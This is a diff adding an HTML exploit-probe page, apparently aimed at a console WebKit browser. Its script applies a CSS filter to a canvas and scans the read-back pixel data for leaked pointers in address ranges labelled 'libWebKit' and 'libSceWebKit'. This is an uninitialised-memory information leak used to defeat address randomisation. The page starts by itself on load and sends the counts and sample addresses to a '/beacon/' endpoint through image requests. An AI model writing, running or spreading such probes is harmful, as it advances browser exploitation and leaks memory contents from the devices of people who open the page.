@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V993d — FilterImage uninit pointer scan</title>
+<style>body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:18px;color:#7ee787}pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:500px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+button{background:#1b2a3f;color:#9ecbff;border:1px solid #2d3a4d;padding:12px 24px;font-size:16px;border-radius:8px;cursor:pointer;margin:8px 0}
+</style></head><body>
+<h1>V993d — FilterImage uninit pointer scan</h1>
+<div id="st" class="bad">جارٍ...</div>
+<button onclick="runAll()">تشغيل (Run)</button>
+<pre id="out"></pre>
+<script>
+function qs(name, def) {
+  var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : def;
+}
+var RUN = qs('cb', '993dx');
+var ITERS = parseInt(qs('it', '5'), 10) || 5;
+var FILTER = qs('filter', 'translate(100px, 100px) blur(0.1px)');
+var SIZE = parseInt(qs('size', '256'), 10) || 256;
+
+function bk(tag, body) {
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(body) + '&t=' + Date.now() + '&s=1&run=' + RUN;
+  } catch(e) {}
+}
+function say(s) { var o = document.getElementById('out'); if(o) o.textContent += s + '\n'; }
+
+var ptrRanges = {
+  'libWebKit': [0x800000000, 0x900000000],
+  'libSceWebKit': [0x900000000, 0xa00000000],
+  'anyHigh': [0x100000000, 0xffffffffffffffff]
+};
+
+function runProbe() {
+  try {
+    var c = document.createElement('canvas');
+    c.width = SIZE; c.height = SIZE;
+    var ctx = c.getContext('2d', {willReadFrequently: true});
+    ctx.fillStyle = '#ff0000';
+    ctx.fillRect(0, 0, SIZE/2, SIZE/2);
+    ctx.fillStyle = '#00ff00';
+    ctx.fillRect(SIZE/2, 0, SIZE/2, SIZE/2);
+    ctx.fillStyle = '#0000ff';
+    ctx.fillRect(0, SIZE/2, SIZE/2, SIZE/2);
+    ctx.fillStyle = '#ffff00';
+    ctx.fillRect(SIZE/2, SIZE/2, SIZE/2, SIZE/2);
+
+    var c2 = document.createElement('canvas');
+    c2.width = SIZE; c2.height = SIZE;
+    var ctx2 = c2.getContext('2d', {willReadFrequently: true});
+    ctx2.filter = FILTER;
+    ctx2.drawImage(c, 0, 0);
+
+    var d = ctx2.getImageData(0, 0, SIZE, SIZE).data;
+    var dv = new DataView(d.buffer);
+
+    // Scan all 8-byte aligned values
+    var totalWords = Math.floor(d.length / 8);
+    var nonZeroWords = 0;
+    var ptrWebKit = 0;
+    var ptrHigh = 0;
+    var ptrSamples = [];
+    var maxPtr = 0;
+    var minPtr = 0xffffffffffffffff;
+
+    for (var i = 0; i < totalWords; i++) {
+      var off = i * 8;
+      var lo = dv.getUint32(off, true);
+      var hi = dv.getUint32(off + 4, true);
+      var val = hi * 0x100000000 + lo;
+      if (val !== 0) {
+        nonZeroWords++;
+        if (val >= 0x800000000 && val < 0x900000000) {
+          ptrWebKit++;
+          if (ptrSamples.length < 20) ptrSamples.push('0x' + val.toString(16));
+        } else if (val >= 0x100000000) {
+          ptrHigh++;
+          if (ptrSamples.length < 20 && ptrWebKit === 0) ptrSamples.push('0x' + val.toString(16));
+        }
+        if (val > maxPtr) maxPtr = val;
+        if (val < minPtr && val > 0) minPtr = val;
+      }
+    }
+
+    // Also scan for 4-byte values in high range
+    var ptr4WebKit = 0;
+    for (var i = 0; i < d.length - 3; i += 4) {
+      var val4 = dv.getUint32(i, true);
+      if (val4 >= 0x80000000 && val4 < 0x90000000) ptr4WebKit++;
+    }
+
+    var result = {
+      nonZeroWords: nonZeroWords,
+      totalWords: totalWords,
+      ptrWebKit: ptrWebKit,
+      ptrHigh: ptrHigh,
+      ptr4WebKit: ptr4WebKit,
+      maxPtr: '0x' + maxPtr.toString(16),
+      minPtr: '0x' + minPtr.toString(16),
+      samples: ptrSamples.join(',')
+    };
+
+    bk('SCAN', RUN + '|nonZeroWords=' + nonZeroWords + '|totalWords=' + totalWords
+              + '|ptrWebKit=' + ptrWebKit + '|ptrHigh=' + ptrHigh
+              + '|ptr4WebKit=' + ptr4WebKit + '|maxPtr=' + result.maxPtr
+              + '|minPtr=' + result.minPtr + '|samples=' + result.samples);
+
+    say('nonZeroWords=' + nonZeroWords + '/' + totalWords);
+    say('ptrWebKit(8byte)=' + ptrWebKit);
+    say('ptrHigh(8byte)=' + ptrHigh);
+    say('ptr4WebKit(4byte)=' + ptr4WebKit);
+    say('maxPtr=' + result.maxPtr);
+    say('minPtr=' + result.minPtr);
+    if (ptrSamples.length > 0) say('samples=' + ptrSamples.join(', '));
+
+    return result;
+  } catch(e) {
+    bk('ERR', RUN + '|' + String(e && e.message || e).slice(0,200));
+    say('ERROR: ' + e);
+    return null;
+  }
+}
+
+function finish(results) {
+  var totalPtr = 0;
+  for (var r of results) { if (r) totalPtr += (r.ptrWebKit + r.ptrHigh); }
+  bk('VERDICT', RUN + '|iters=' + results.length + '|totalPtrWebKit=' + results.reduce(function(a,r){return a+(r?r.ptrWebKit:0);},0)
+            + '|totalPtrHigh=' + results.reduce(function(a,r){return a+(r?r.ptrHigh:0);},0)
+            + '|totalPtr4WebKit=' + results.reduce(function(a,r){return a+(r?r.ptr4WebKit:0);},0));
+  bk('DONE', RUN + '|complete');
+  var st = document.getElementById('st');
+  var hasPtr = results.some(function(r){return r && (r.ptrWebKit > 0 || r.ptrHigh > 0);});
+  st.className = hasPtr ? 'ok' : 'bad';
+  st.textContent = hasPtr ? 'POINTERS FOUND in uninit memory' : 'NO pointers in uninit memory';
+  say('\nDone. hasPtr=' + hasPtr);
+}
+
+var allResults = [];
+var curIt = 0;
+
+function runIteration() {
+  if (curIt >= ITERS) { finish(allResults); return; }
+  curIt++;
+  say('--- iteration ' + curIt + ' ---');
+  var r = runProbe();
+  if (r) allResults.push(r);
+  setTimeout(runIteration, 500);
+}
+
+function runAll() {
+  var st = document.getElementById('st');
+  st.className = 'warn';
+  st.textContent = 'جارٍ التشغيل...';
+  say('V993d — FilterImage uninit pointer scan');
+  say('filter=' + FILTER + ' size=' + SIZE + ' iters=' + ITERS);
+  bk('BOOT', RUN + '|V993d pointer scan|iters=' + ITERS + '|filter=' + FILTER + '|size=' + SIZE);
+  allResults = [];
+  curIt = 0;
+  setTimeout(runIteration, 500);
+}
+
+setTimeout(function() { runAll(); }, 1000);
+</script>
+</body></html>
